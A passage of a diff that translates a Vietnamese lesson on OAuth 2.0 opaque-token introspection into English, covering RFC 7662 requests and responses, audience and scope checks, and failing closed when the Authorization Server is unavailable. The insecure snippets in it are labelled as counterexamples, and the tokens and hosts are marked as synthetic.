@@ -1,60 +1,60 @@
-# Introspection endpoint cho opaque token
+# Introspection Endpoint for Opaque Tokens
 
-## Mục tiêu học tập
+## Learning Objectives
 
-Sau bài học này, bạn có thể:
+After this lesson, you will be able to:
 
-- Giải thích **opaque access token** và vì sao Resource Server (RS) thường phải hỏi **Authorization Server (AS)** về trạng thái token thay vì tự đọc claims như JWT.
-- Mô tả vai trò **introspection endpoint** theo RFC 7662 trong xác thực, phân quyền và vòng đời token.
-- Phân tích request **HTTP POST**, tham số **token**, **token_type_hint** tùy chọn, yêu cầu TLS và xác thực/ủy quyền bên gọi introspection.
-- Diễn giải response **active=true/false** và metadata tùy chọn: **scope, client_id, sub, aud, iss, exp, nbf, iat, jti, token_type**.
-- Phân biệt token không hoạt động với caller introspection không hợp lệ và AS không khả dụng; xử lý **fail closed** đúng cách.
-- Thiết kế RS kiểm **audience, scope, loại token, issuer, hạn sử dụng và permission trên tài nguyên/tenant**, không chỉ dựa vào active=true.
-- Hiểu tradeoff giữa **cache introspection, độ mới revocation, latency và availability**, cùng sender-constraining DPoP/mTLS.
-- Sử dụng ví dụ HTTP, Mermaid, Java/Spring Security, pseudocode và negative tests để đánh giá triển khai.
+- Explain **opaque access tokens** and why a Resource Server (RS) typically must ask the **Authorization Server (AS)** about token state instead of reading claims directly like a JWT.
+- Describe the role of the **introspection endpoint** per RFC 7662 in authentication, authorization, and token lifecycle management.
+- Analyze the **HTTP POST** request, the **token** parameter, the optional **token_type_hint**, TLS requirements, and caller authentication/authorization for introspection.
+- Interpret the **active=true/false** response and optional metadata: **scope, client_id, sub, aud, iss, exp, nbf, iat, jti, token_type**.
+- Distinguish an inactive token from an invalid introspection caller and an unavailable AS; handle **fail closed** properly.
+- Design an RS that checks **audience, scope, token type, issuer, expiration, and resource/tenant permissions**, rather than relying solely on `active=true`.
+- Understand the trade-offs between **introspection caching, revocation freshness, latency, and availability**, along with DPoP/mTLS sender-constraining.
+- Use HTTP examples, Mermaid diagrams, Java/Spring Security, pseudocode, and negative tests to evaluate implementations.
 
-## 1. Introspection giải quyết vấn đề gì?
+## 1. What Problem Does Introspection Solve?
 
-Trong OAuth 2.0, **access token** là credential mà client trình cho Resource Server để yêu cầu truy cập dữ liệu/hành động. Có hai kiểu phổ biến:
+In OAuth 2.0, an **access token** is a credential that a client presents to a Resource Server to request access to data or actions. There are two common styles:
 
-- **JWT access token:** chứa claims theo token profile; RS có thể xác minh chữ ký, issuer, audience và thời hạn bằng cấu hình khóa đáng tin.
-- **Opaque access token:** là giá trị mà RS **không được giả định có thể tự giải mã hoặc lấy claims**. AS có thể lưu token dưới dạng reference tới grant record và quản lý trạng thái tập trung.
+- **JWT access token:** contains claims according to a token profile; the RS can verify the signature, issuer, audience, and lifetime using a trusted key configuration.
+- **Opaque access token:** a value that the RS **must not assume it can decode or extract claims from on its own**. The AS may store the token as a reference to a grant record and manage its state centrally.
 
-Ví dụ opaque token **giả**:
+Example of a **synthetic** opaque token:
 
 ~~~text
 EXAMPLE_OPAQUE_ACCESS_TOKEN_8nR31vkT
 ~~~
 
-Nhìn chuỗi token trên, RS không thể biết một cách tin cậy:
+Looking at that token string, the RS cannot reliably tell:
 
-- Token do AS nào cấp?
-- Token đã bị revoke hoặc hết hạn chưa?
-- Token dành cho Orders API hay Payments API?
-- Token có scope **orders:read** không?
-- Token thuộc principal/client nào?
-- Token có bị ràng với sender key/certificate không?
+- Which AS issued the token?
+- Has the token been revoked or expired?
+- Is the token intended for the Orders API or the Payments API?
+- Does the token have the **orders:read** scope?
+- Which principal/client does the token belong to?
+- Is the token bound to a sender key/certificate?
 
-**OAuth 2.0 Token Introspection** theo **RFC 7662** cung cấp giao thức để một RS được phép gửi token tới AS và nhận trạng thái cùng metadata cần thiết.
+**OAuth 2.0 Token Introspection** per **RFC 7662** provides a protocol for an authorized RS to send a token to the AS and receive its status along with the necessary metadata.
 
 ~~~text
 Client -> Orders API: Bearer opaque access token
-Orders API -> AS: HTTPS POST /introspect với token, xác thực RS
-AS -> Orders API: JSON {active, metadata được phép}
-Orders API: kiểm audience, scope, type, principal, permission
-Orders API -> Client: dữ liệu hoặc từ chối
+Orders API -> AS: HTTPS POST /introspect with token, RS authentication
+AS -> Orders API: JSON {active, permitted metadata}
+Orders API: check audience, scope, type, principal, permission
+Orders API -> Client: data or denial
 ~~~
 
-**Introspection không phát access token mới.** Nó cũng không thay việc RS kiểm quyền đối với từng tài nguyên.
+**Introspection does not issue new access tokens.** Nor does it replace the RS checking permissions on each individual resource.
 
-## 2. Vai trò và trust boundary
+## 2. Roles and Trust Boundaries
 
-| Bên | Trách nhiệm | Không được tự giả định |
+| Party | Responsibility | Must Not Assume |
 | --- | --- | --- |
-| **OAuth Client** | Xin access token đúng grant/resource/scope, gửi token tới API. | Có Bearer token là gọi được mọi API. |
-| **Authorization Server** | Phát token, quản lý trạng thái, xác thực bên introspect, quyết định metadata được trả. | Mọi bên gửi token đều được quyền xem claims của token đó. |
-| **Resource Server** | Lấy token từ request, introspect tại AS tin cậy, áp policy audience/scope/permission. | active=true đồng nghĩa mọi request hợp lệ. |
-| **End-User/Resource Owner** | Có thể là chủ thể của một grant. | Mọi token đều gắn với End-User; client_credentials có thể là service principal. |
+| **OAuth Client** | Request an access token with the right grant/resource/scope and send the token to the API. | Holding a Bearer token allows calling every API. |
+| **Authorization Server** | Issue tokens, manage state, authenticate the introspecting caller, decide what metadata to return. | Anyone sending a token is authorized to view that token's claims. |
+| **Resource Server** | Extract the token from the request, introspect at a trusted AS, enforce audience/scope/permission policies. | `active=true` means every request is valid. |
+| **End-User/Resource Owner** | May be the subject of a grant. | Every token is tied to an End-User; `client_credentials` can be a service principal. |
 
 ~~~mermaid
 sequenceDiagram
@@ -64,41 +64,41 @@ sequenceDiagram
     participant DB as Token/Grant Store
 
     C->>RS: GET /api/orders, Bearer opaque AT
-    RS->>AS: HTTPS POST /introspect với token và RS authentication
-    AS->>AS: Xác thực, ủy quyền RS được introspect
-    AS->>DB: Tra token, grant, expiry, revocation
-    DB-->>AS: Metadata và trạng thái
-    AS-->>RS: active + metadata được phép
-    RS->>RS: Kiểm type, issuer, aud, scope, quyền tài nguyên
-    alt Mọi kiểm tra đạt
-        RS-->>C: Dữ liệu được phép
-    else Token hoặc quyền không hợp lệ
-        RS-->>C: 401/403 theo tình huống
+    RS->>AS: HTTPS POST /introspect with token and RS authentication
+    AS->>AS: Authenticate and authorize RS for introspection
+    AS->>DB: Look up token, grant, expiry, revocation
+    DB-->>AS: Metadata and status
+    AS-->>RS: active + permitted metadata
+    RS->>RS: Check type, issuer, aud, scope, resource permissions
+    alt All checks pass
+        RS-->>C: Permitted data
+    else Token or permissions invalid
+        RS-->>C: 401/403 per scenario
     end
 ~~~
 
-**Hai quyết định khác nhau:**
+**Two distinct decisions:**
 
-1. AS xác định token có hoạt động và caller có được nhận metadata của nó không.
-2. RS xác định token có **dành đúng API** và principal/client có được thực hiện hành động trên resource cụ thể không.
+1. The AS determines whether the token is active and whether the caller is allowed to receive its metadata.
+2. The RS determines whether the token is **intended for the right API** and whether the principal/client is authorized to perform the action on the specific resource.
 
-Một kết quả introspection không chuyển toàn bộ trách nhiệm phân quyền nghiệp vụ về AS.
+An introspection result does not shift all business authorization responsibility onto the AS.
 
-## 3. Opaque token khác JWT như thế nào?
+## 3. How Do Opaque Tokens Differ from JWTs?
 
-| Tiêu chí | Opaque access token | JWT access token |
+| Criterion | Opaque Access Token | JWT Access Token |
 | --- | --- | --- |
-| **Định dạng** | Chuỗi opaque/reference theo AS. | JWT có header/payload và chữ ký theo profile. |
-| **RS đọc claims trực tiếp?** | Không; cần cơ chế xác minh từ AS/store đáng tin. | Có thể sau khi xác minh chữ ký/issuer/thuật toán. |
-| **Trạng thái thu hồi** | AS có thể trả active=false tại introspection. | JWT offline cần bổ sung denylist/introspection/TTL/policy nếu muốn thu hồi nhanh. |
-| **Chi phí mỗi lần kiểm** | Có thể cần network round-trip hoặc cache. | Thường xác minh local nhanh hơn. |
-| **Rủi ro bị sao chép** | Có nếu là Bearer token. | Có nếu là Bearer token. |
-| **Audience/scope** | Metadata do AS trả theo hợp đồng. | Claims trong token đã ký theo profile. |
-| **Sender-constraining** | Có thể hỗ trợ theo profile. | Có thể hỗ trợ theo profile. |
+| **Format** | Opaque/reference string defined by the AS. | JWT with header/payload and signature per profile. |
+| **Does RS read claims directly?** | No; requires a verification mechanism from a trusted AS/store. | Yes, after verifying signature/issuer/algorithm. |
+| **Revocation state** | The AS can return `active=false` upon introspection. | Offline JWT requires an additional denylist/introspection/TTL/policy if fast revocation is needed. |
+| **Per-check cost** | May require a network round-trip or cache. | Local verification is usually faster. |
+| **Copying risk** | Yes, if it is a Bearer token. | Yes, if it is a Bearer token. |
+| **Audience/scope** | Metadata returned by the AS under contract. | Claims inside the signed token per profile. |
+| **Sender-constraining** | Can be supported per profile. | Can be supported per profile. |
 
-**Opaque không đồng nghĩa an toàn hơn JWT trong mọi trường hợp**. Nó giúp RS không phải tự đọc cấu trúc token và có thể hỗ trợ trạng thái tập trung. Nhưng nếu RS **bỏ kiểm audience/scope**, một opaque token active vẫn có thể bị dùng sai API.
+**Opaque does not automatically mean safer than JWT in every case.** It prevents the RS from having to parse token structure itself and can support centralized state. However, if the RS **skips checking audience/scope**, an active opaque token can still be misused on the wrong API.
 
-Không viết:
+Do not write:
 
 ~~~text
 if token contains ".":
@@ -107,30 +107,30 @@ else:
     trust opaque token
 ~~~
 
-Hình dạng chuỗi không chứng minh issuer/token type. RS phải có cấu hình về token profile và trust domain.
+The string shape does not prove the issuer or token type. The RS must be configured with the token profile and trust domain.
 
-### Access, ID và refresh token có mục đích riêng
+### Access, ID, and Refresh Tokens Have Distinct Purposes
 
-- **Access token** dành cho Resource Server.
-- **ID token** trong OIDC là assertion xác thực dành cho Relying Party/client.
-- **Refresh token** dành cho Authorization Server token endpoint để xin token mới.
+- **Access token** is intended for the Resource Server.
+- **ID token** in OIDC is an authentication assertion intended for the Relying Party/client.
+- **Refresh token** is intended for the Authorization Server token endpoint to obtain new tokens.
 
-Nếu AS nhận diện được một refresh token trong introspection, **RS vẫn không được coi đó là access token hợp lệ**.
+Even if the AS recognizes a refresh token during introspection, **the RS must never treat it as a valid access token**.
 
-## 4. RFC 7662 quy định giao diện nào?
+## 4. What Interface Does RFC 7662 Specify?
 
-**RFC 7662 — OAuth 2.0 Token Introspection** quy định:
+**RFC 7662 — OAuth 2.0 Token Introspection** specifies:
 
-- Endpoint nhận request **HTTP POST**.
-- Body là **application/x-www-form-urlencoded**.
-- Tham số **token** là bắt buộc.
-- **token_type_hint** là tùy chọn, chỉ mang tính gợi ý.
-- Endpoint **phải được bảo vệ bằng TLS**.
-- AS cần **xác thực/ủy quyền bên gọi** để ngăn truy vấn token tùy tiện.
-- Response JSON có trường **active** kiểu boolean bắt buộc.
-- Các metadata khác **không phải lúc nào cũng được trả**.
+- The endpoint accepts **HTTP POST** requests.
+- The body is **application/x-www-form-urlencoded**.
+- The **token** parameter is required.
+- **token_type_hint** is optional and only advisory.
+- The endpoint **must be protected by TLS**.
+- The AS must **authenticate/authorize the caller** to prevent arbitrary token queries.
+- The JSON response has a required boolean **active** field.
+- Other metadata **is not always returned**.
 
-Ví dụ các endpoint giả:
+Example synthetic endpoints:
 
 ~~~text
 Authorization endpoint:
@@ -143,13 +143,13 @@ Introspection endpoint:
     https://identity.example.test/oauth2/introspect
 ~~~
 
-Tên đường dẫn chỉ là ví dụ. Nếu AS hỗ trợ metadata theo **RFC 8414**, cấu hình đáng tin có thể chứa **introspection_endpoint**. RS chỉ lấy URI này từ **issuer metadata/configuration được tin cậy**.
+The path names are only examples. If the AS supports metadata per **RFC 8414**, trusted configuration may contain **introspection_endpoint**. The RS must obtain this URI only from **trusted issuer metadata/configuration**.
 
-**Không lấy introspection URL từ query parameter, JWT header hoặc chính opaque token do caller gửi.** Điều đó có thể gây SSRF và lộ credential.
+**Do not obtain the introspection URL from a query parameter, JWT header, or the opaque token itself sent by the caller.** Doing so can cause SSRF and credential leakage.
 
-## 5. HTTP introspection request
+## 5. HTTP Introspection Request
 
-Client gửi Bearer token tới Orders API:
+The client sends a Bearer token to the Orders API:
 
 ~~~http
 GET /api/orders?status=OPEN HTTP/1.1
@@ -157,7 +157,7 @@ Host: orders.example.test
 Authorization: Bearer EXAMPLE_OPAQUE_ACCESS_TOKEN
 ~~~
 
-Orders API gửi token tới AS:
+The Orders API sends the token to the AS:
 
 ~~~http
 POST /oauth2/introspect HTTP/1.1
@@ -169,35 +169,35 @@ Accept: application/json
 token=EXAMPLE_OPAQUE_ACCESS_TOKEN&token_type_hint=access_token
 ~~~
 
-Các giá trị EXAMPLE chỉ để minh họa. Trong thực tế, kết nối phải là **HTTPS**, credential phải được bảo vệ. HTTP Basic dùng Base64, **không mã hóa bí mật**, nên không thay TLS.
+The `EXAMPLE` values are illustrative only. In practice, the connection must be **HTTPS** and credentials must be protected. HTTP Basic uses Base64, which **does not encrypt secrets**, so it does not replace TLS.
 
-### Các trường request
+### Request Fields
 
-| Field | Bắt buộc? | Ý nghĩa |
+| Field | Required? | Meaning |
 | --- | --- | --- |
-| **token** | Có. | Token RS muốn AS kiểm tra. |
-| **token_type_hint** | Không. | Gợi ý loại token, ví dụ access_token để AS tối ưu lookup. |
-| **RS authentication** | Theo chính sách AS, endpoint phải được bảo vệ. | Xác định và ủy quyền bên hỏi token. |
-| **Profile-specific fields** | Tùy AS. | Ràng buộc metadata theo hợp đồng mở rộng. |
+| **token** | Yes. | The token the RS wants the AS to inspect. |
+| **token_type_hint** | No. | Hint about the token type, e.g. `access_token`, to help the AS optimize lookup. |
+| **RS authentication** | Per AS policy; endpoint must be protected. | Identifies and authorizes the party querying the token. |
+| **Profile-specific fields** | Depends on AS. | Metadata bindings per an extension contract. |
 
-### token_type_hint không xác thực token type
+### `token_type_hint` Does Not Validate Token Type
 
-Một caller có thể gửi token_type_hint=access_token ngay cả khi token thật không phải AT. **AS không được coi hint là chứng cứ**; RS cũng không được dùng hint thay việc kiểm loại token trong response/profile.
+A caller may send `token_type_hint=access_token` even when the actual token is not an AT. **The AS must not treat the hint as proof**; nor may the RS use the hint in place of checking the token type in the response/profile.
 
-### Không gửi token trong URL
+### Do Not Send the Token in the URL
 
-Sai:
+Wrong:
 
 ~~~http
 GET /oauth2/introspect?token=EXAMPLE_OPAQUE_ACCESS_TOKEN HTTP/1.1
 Host: identity.example.test
 ~~~
 
-URL có thể bị ghi vào proxy/access logs, analytics hoặc history. RFC 7662 sử dụng **POST form body**, và hệ thống vẫn phải redact **body chứa token** trong log.
+URLs can be recorded in proxy/access logs, analytics, or browser history. RFC 7662 uses a **POST form body**, and systems must still redact the **body containing the token** from logs.
 
-## 6. Response khi token hoạt động
+## 6. Response When a Token Is Active
 
-AS xác thực caller, xác minh token và trả một response minh họa:
+The AS authenticates the caller, verifies the token, and returns an illustrative response:
 
 ~~~http
 HTTP/1.1 200 OK
@@ -220,61 +220,61 @@ Pragma: no-cache
 }
 ~~~
 
-Các NumericDate thuộc dữ liệu giả trong quá khứ, **không phải credential hiện hành**.
+These `NumericDate` values belong to synthetic past data and are **not current credentials**.
 
-**active là trường bắt buộc của RFC 7662; nhiều trường khác là tùy chọn.** Không được mặc định mọi AS đều trả aud, iss, token_type, exp hoặc sub. RS cần hợp đồng metadata cụ thể để quyết định có đủ dữ liệu xác minh không.
+**`active` is the required RFC 7662 field; many other fields are optional.** Never assume every AS returns `aud`, `iss`, `token_type`, `exp`, or `sub`. The RS needs a concrete metadata contract to determine whether it has enough data to verify the token.
 
-### active=true nói gì?
+### What Does `active=true` Say?
 
-Nó cho biết AS coi token **đang hoạt động tại thời điểm xử lý**, trong phạm vi thông tin mà AS được phép tiết lộ cho caller.
+It indicates that the AS considers the token **active at the time of processing**, within the scope of information the AS is permitted to disclose to the caller.
 
-**Nó không tự nói rằng:**
+**It does not by itself state that:**
 
-- Token được cấp cho API hiện tại.
-- Token có scope của endpoint.
-- Principal có quyền tại tenant hay trên bản ghi.
-- Token chắc chắn là access token, không phải loại token khác.
-- Caller có proof của sender-bound token.
-- Token không thể bị revoke sau response hoặc cache result.
-- Hành động này tuân thủ business policy.
+- The token was issued for the current API.
+- The token has the endpoint's required scope.
+- The principal has permissions in the tenant or on the record.
+- The token is definitely an access token rather than another token type.
+- The caller holds proof for a sender-bound token.
+- The token cannot be revoked after the response or cached result.
+- The action complies with business policy.
 
-## 7. Ý nghĩa metadata trong response
+## 7. Meaning of Metadata in the Response
 
-| Trường | Ý nghĩa | Kiểm tra cần thiết |
+| Field | Meaning | Required Check |
 | --- | --- | --- |
-| **active** | Token đang hoạt động theo AS. | Chỉ tiếp tục nếu boolean true. |
-| **client_id** | OAuth client đã nhận token. | Có thể áp allowlist client. |
-| **scope** | Scope đã cấp, thường là chuỗi cách nhau bằng dấu cách. | Kiểm đúng scope endpoint, không substring. |
-| **token_type** | Token type theo AS, ví dụ Bearer. | Chỉ nhận token profile được hỗ trợ. |
-| **sub** | Subject theo issuer/grant. | Phân biệt End-User và service principal. |
-| **aud** | Resource Server/bên nhận dự kiến. | Kiểm đúng identifier của RS hiện tại. |
-| **iss** | Issuer phát token. | Kiểm issuer đáng tin. |
-| **exp** | Token expiry theo NumericDate. | Kiểm hạn, giới hạn cache TTL. |
-| **nbf** | Token chưa có hiệu lực trước thời điểm này. | Kiểm theo profile. |
-| **iat** | Thời điểm token được phát. | Áp policy độ mới nếu cần. |
-| **jti** | Token identifier. | Audit/revocation nếu profile dùng; không thay authz. |
-| **username** | Tên thân thiện nếu AS cung cấp. | Không dùng làm identity key tin cậy. |
+| **active** | Token is active according to the AS. | Proceed only if boolean `true`. |
+| **client_id** | OAuth client that received the token. | Can enforce a client allowlist. |
+| **scope** | Granted scopes, usually a space-separated string. | Check exact endpoint scope, not substring. |
+| **token_type** | Token type per the AS, e.g., `Bearer`. | Accept only supported token profiles. |
+| **sub** | Subject per issuer/grant. | Distinguish End-User from service principal. |
+| **aud** | Intended Resource Server/recipient. | Check exact identifier of the current RS. |
+| **iss** | Issuer that minted the token. | Check trusted issuer. |
+| **exp** | Token expiry as `NumericDate`. | Check expiration and cap cache TTL. |
+| **nbf** | Token is not valid before this time. | Check per profile. |
+| **iat** | Time when the token was issued. | Apply freshness policy if needed. |
+| **jti** | Token identifier. | Audit/revocation if used by profile; does not replace authz. |
+| **username** | Friendly name if provided by the AS. | Do not use as a trusted identity key. |
 
-### Audience không phải client ID
+### Audience Is Not Client ID
 
-Ví dụ:
+Example:
 
 ~~~text
 client_id = dashboard-web
 aud = https://orders.example.test/api
 ~~~
 
-client_id chỉ **ứng dụng được cấp token**, còn aud là **API được phép nhận token**. RS kiểm đúng aud không phải so client_id với tên API.
+`client_id` identifies the **application that was issued the token**, whereas `aud` is the **API authorized to receive the token**. An RS checking `aud` properly does not compare `client_id` against the API name.
 
-### Scope phải so nguyên giá trị
+### Scope Must Be Matched as Exact Values
 
-Ví dụ scope được cấp:
+Example granted scopes:
 
 ~~~text
 orders:read orders:search
 ~~~
 
-Đúng:
+Right:
 
 ~~~text
 required = "orders:read"
@@ -282,27 +282,27 @@ granted = splitBySpaces(scope)
 allow only if required is an exact member of granted
 ~~~
 
-Sai:
+Wrong:
 
 ~~~text
 scope.includes("read")
 scope.startsWith("orders")
 ~~~
 
-Tên scope tương tự hoặc chứa nhau không có nghĩa cùng quyền.
+Similar or overlapping scope names do not imply the same permission.
 
-## 8. Response khi token không hoạt động
+## 8. Response When a Token Is Inactive
 
-Token có thể:
+A token may:
 
-- Không tồn tại ở AS.
-- Đã hết hạn hoặc chưa thỏa thời điểm hiệu lực.
-- Đã bị thu hồi.
-- Có grant/client bị vô hiệu theo policy.
-- Không thuộc loại AS hỗ trợ.
-- Không được phép tiết lộ cho caller đang introspect.
+- Not exist at the AS.
+- Be expired or not yet within its validity window.
+- Have been revoked.
+- Have a disabled grant/client under policy.
+- Not belong to a type supported by the AS.
+- Not be permitted for disclosure to the introspecting caller.
 
-Một response bảo vệ thông tin:
+An information-protecting response:
 
 ~~~http
 HTTP/1.1 200 OK
@@ -314,33 +314,33 @@ Cache-Control: no-store
 }
 ~~~
 
-**HTTP 200 chỉ nói introspection request đã được xử lý**, không chứng minh access token hợp lệ.
+**HTTP 200 only means the introspection request was processed**; it does not prove the access token is valid.
 
-RFC 7662 khuyến nghị **không trả thông tin thêm về inactive token ngoài active=false**. Điều này giúp hạn chế **token enumeration** và tiết lộ claims.
+RFC 7662 recommends **not returning additional information about an inactive token beyond `active=false`**. This helps limit **token enumeration** and claims disclosure.
 
-### Hành động của RS
+### Actions for the RS
 
-1. Không tạo authenticated principal từ token.
-2. Không thực hiện API action.
-3. Trả lỗi thích hợp, thường HTTP **401** với Bearer error **invalid_token** theo RFC 6750.
-4. Không log raw token.
-5. Không gửi token thử lần lượt sang AS khác để tìm nơi trả active=true.
+1. Do not create an authenticated principal from the token.
+2. Do not execute the API action.
+3. Return an appropriate error, typically HTTP **401** with Bearer error **invalid_token** per RFC 6750.
+4. Do not log the raw token.
+5. Do not send the token sequentially to other AS instances to hunt for one that returns `active=true`.
 
-**active=false không phải lời mời bỏ xác minh** hay cấp quyền mặc định khi endpoint bận.
+**`active=false` is not an invitation to skip verification** or grant default access when the endpoint is busy.
 
-## 9. Phân biệt token inactive, caller không hợp lệ và AS unavailable
+## 9. Distinguishing Inactive Tokens, Invalid Callers, and Unavailable AS
 
-| Phản hồi introspection | Ý nghĩa | RS nên làm |
+| Introspection Response | Meaning | What RS Should Do |
 | --- | --- | --- |
-| **HTTP 200, active=true**, schema và metadata hợp lệ | Token có thể tiếp tục qua authorization checks. | Kiểm type/iss/aud/scope/permission. |
-| **HTTP 200, active=false** | Token không được AS xác nhận hoạt động. | Từ chối token. |
-| **HTTP 401/403** | Credential/authorization của RS caller không hợp lệ. | Không cho phép, cảnh báo cấu hình. |
-| **HTTP 5xx, timeout, lỗi TLS** | Không có kết quả xác minh đáng tin. | Fail closed, xử lý lỗi vận hành. |
-| **HTTP 200 JSON malformed** | Không có metadata hợp lệ. | Fail closed và ghi cảnh báo. |
-| **active=true nhưng aud sai** | Token hoạt động nhưng dành cho RS khác. | Từ chối. |
-| **active=true nhưng scope thiếu** | Token hoạt động nhưng không đủ quyền endpoint. | Từ chối authorization. |
+| **HTTP 200, active=true**, valid schema and metadata | Token may proceed through authorization checks. | Check type/iss/aud/scope/permission. |
+| **HTTP 200, active=false** | Token is not confirmed active by the AS. | Reject the token. |
+| **HTTP 401/403** | RS caller's credential/authorization is invalid. | Deny access, alert on configuration. |
+| **HTTP 5xx, timeout, TLS error** | No trustworthy verification result. | Fail closed, handle operational error. |
+| **HTTP 200 malformed JSON** | No valid metadata available. | Fail closed and log an alert. |
+| **active=true but wrong aud** | Token is active but intended for a different RS. | Reject. |
+| **active=true but missing scope** | Token is active but lacks endpoint permission. | Reject authorization. |
 
-### A. Token inactive
+### A. Inactive Token
 
 ~~~http
 HTTP/1.1 200 OK
@@ -349,38 +349,38 @@ Content-Type: application/json
 {"active":false}
 ~~~
 
-RS trả 401 invalid_token theo Bearer profile.
+The RS returns `401 invalid_token` per the Bearer profile.
 
-### B. RS không được phép introspect
+### B. RS Not Authorized to Introspect
 
 ~~~http
 HTTP/1.1 401 Unauthorized
 WWW-Authenticate: Basic realm="introspection"
 ~~~
 
-Đây là **lỗi xác thực caller RS với AS**, không phải bằng chứng token inactive. Không chuyển HTTP 401 của AS thành active=true hoặc giả định mọi token đều bị revoke; cần điều tra credential và cấu hình.
+This is an **RS caller authentication error with the AS**, not proof that the token is inactive. Do not turn an AS HTTP 401 into `active=true` or assume every user token was revoked; investigate credentials and configuration.
 
-### C. AS timeout/503
+### C. AS Timeout/503
 
-Nếu AS không trả kết quả, RS không xác minh được token. **Không cho phép request theo nhánh mặc định**. Có thể trả HTTP 503 cho client theo chính sách vận hành để phân biệt AS unavailable với token sai, nhưng **quyền truy cập vẫn bị chặn**.
+If the AS does not return a result, the RS cannot verify the token. **Do not allow the request by default branch.** HTTP 503 may be returned to the client per operational policy to distinguish an unavailable AS from an invalid token, while **still blocking access**.
 
-### 401 và 403 khi trả API response
+### 401 vs. 403 When Returning an API Response
 
-- **401 Unauthorized**: Bearer token thiếu/sai/không được chấp nhận.
-- **403 Forbidden**: token/principal đã xác minh nhưng thiếu scope hoặc permission.
+- **401 Unauthorized**: Bearer token missing, invalid, or unacceptable.
+- **403 Forbidden**: token/principal is verified, but lacks scope or permission.
 
-Đối với Bearer token, RFC 6750 định nghĩa các error như invalid_token và insufficient_scope. HTTP status chính xác còn tùy gateway/framework/chính sách; **không tiết lộ secret hoặc claims nhạy cảm trong error message**.
+For Bearer tokens, RFC 6750 defines errors such as `invalid_token` and `insufficient_scope`. The exact HTTP status depends on the gateway/framework/policy; **do not leak secrets or sensitive claims in error messages**.
 
-## 10. Quy tắc cốt lõi: active=true chưa đủ
+## 10. Core Rule: `active=true` Is Not Enough
 
-Sai:
+Wrong:
 
 ~~~text
 if introspectionResponse.active == true:
     allowAllRequests()
 ~~~
 
-Tốt hơn:
+Better:
 
 ~~~text
 ALLOW =
@@ -396,75 +396,75 @@ ALLOW =
     AND resource/tenant policy allows action
 ~~~
 
-Không thay **audience** bằng issuer hoặc scope. Không dùng role do browser gửi để thay quyền từ server.
+Do not substitute issuer or scope for **audience**. Do not use a browser-submitted role to replace server-side permissions.
 
-### Khi thiếu aud hoặc metadata bắt buộc
+### When `aud` or Required Metadata Is Missing
 
-Nếu RS được cấu hình **bắt buộc audience restriction**, nhưng AS trả active=true mà **không có aud**, RS không đủ thông tin để chấp nhận theo hợp đồng. Phải **từ chối hoặc dùng cơ chế ràng buộc recipient đáng tin đã thiết kế**, không tự suy token dành cho mọi API.
+If the RS is configured to **require audience restriction**, yet the AS returns `active=true` **without `aud`**, the RS lacks sufficient information to accept under the contract. It must **reject or rely on a designed, trusted recipient-binding mechanism**, never assuming the token is valid for all APIs.
 
-### Multiple issuers
+### Multiple Issuers
 
-Nếu RS hỗ trợ nhiều AS, không tự POST cùng một opaque token đến **mọi introspection endpoint**. Việc này làm lộ credential cho issuer không phát token. Phải có trusted issuer routing/context, hoặc tách trust domains/RS khi không xác định được issuer an toàn.
+If the RS supports multiple AS instances, do not automatically POST the same opaque token to **every introspection endpoint**. Doing so leaks the credential to issuers that did not mint the token. Use trusted issuer routing/context, or separate trust domains/RS instances when the issuer cannot be determined safely.
 
-## 11. Quy trình ra quyết định ở Resource Server
+## 11. Decision Flow at the Resource Server
 
 ~~~mermaid
 flowchart TD
-    A["Request có opaque Bearer token"] --> B{"Token/transport hợp lệ?"}
-    B -->|Không| U["401 authentication failure"]
-    B -->|Có| C["POST /introspect tới AS tin cậy"]
-    C --> D{"HTTP/auth/JSON introspection hợp lệ?"}
-    D -->|Không| S["Fail closed; báo lỗi vận hành"]
-    D -->|Có| E{"active == true?"}
-    E -->|Không| U
-    E -->|Có| F{"Token type, iss, aud, thời gian đúng?"}
-    F -->|Không| U
-    F -->|Có| G{"Sender proof hợp lệ nếu cần?"}
-    G -->|Không| U
-    G -->|Có| H{"Scope endpoint đủ?"}
-    H -->|Không| V["403 insufficient_scope"]
-    H -->|Có| I{"Principal/tenant/resource permission đủ?"}
-    I -->|Không| W["403/404 theo policy"]
-    I -->|Có| OK["Thực thi nghiệp vụ"]
+    A["Request with opaque Bearer token"] --> B{"Valid token/transport?"}
+    B -->|No| U["401 authentication failure"]
+    B -->|Yes| C["POST /introspect to trusted AS"]
+    C --> D{"Valid introspection HTTP/auth/JSON?"}
+    D -->|No| S["Fail closed; report operational error"]
+    D -->|Yes| E{"active == true?"}
+    E -->|No| U
+    E -->|Yes| F{"Token type, iss, aud, time valid?"}
+    F -->|No| U
+    F -->|Yes| G{"Valid sender proof if required?"}
+    G -->|No| U
+    G -->|Yes| H{"Endpoint scope sufficient?"}
+    H -->|No| V["403 insufficient_scope"]
+    H -->|Yes| I{"Principal/tenant/resource permission sufficient?"}
+    I -->|No| W["403/404 per policy"]
+    I -->|Yes| OK["Execute business logic"]
 ~~~
 
-**Một request không được phép sửa dữ liệu, gửi email hoặc gọi downstream bằng quyền mạnh trước khi hoàn tất validation.**
+**A request must never modify data, send emails, or invoke privileged downstream services before validation completes.**
 
-Nếu có nhiều Authorization Server, hãy định tuyến token theo **trusted context**; không truy vấn thử mọi AS để tìm nơi trả active=true vì đó là credential exfiltration.
+If multiple Authorization Servers exist, route tokens via **trusted context**; do not probe every AS to find one returning `active=true`, as that constitutes credential exfiltration.
 
-## 12. Authorization Server bảo vệ introspection như thế nào?
+## 12. How Does the Authorization Server Protect Introspection?
 
-Introspection không chỉ là query database trả JSON cho mọi request. AS có trách nhiệm:
+Introspection is not merely a database query returning JSON to any request. The AS is responsible for:
 
-1. **Xác thực caller** bằng client_secret_basic, private_key_jwt, mTLS hoặc cơ chế hợp lệ được đăng ký và hỗ trợ.
-2. **Ủy quyền caller** được introspect token nào; Orders RS không nhất thiết được đọc metadata token Payments.
-3. **Tra token/grant** và đánh giá tồn tại, expiry, revocation, client/grant trạng thái, time constraints.
-4. **Chỉ trả metadata cần thiết** theo quyền RS; tránh lộ PII, token inactive hoặc claims quá rộng.
-5. **Bảo vệ truy vấn** bằng TLS, rate limiting, audit và quản lý kho token.
-6. **Trả schema đúng**, không trả active là string hoặc mặc định thành true khi database lỗi.
+1. **Authenticating the caller** using `client_secret_basic`, `private_key_jwt`, mTLS, or a valid registered and supported mechanism.
+2. **Authorizing which tokens the caller** may introspect; Orders RS should not necessarily read metadata of Payments tokens.
+3. **Looking up the token/grant** and evaluating existence, expiry, revocation, client/grant status, and time constraints.
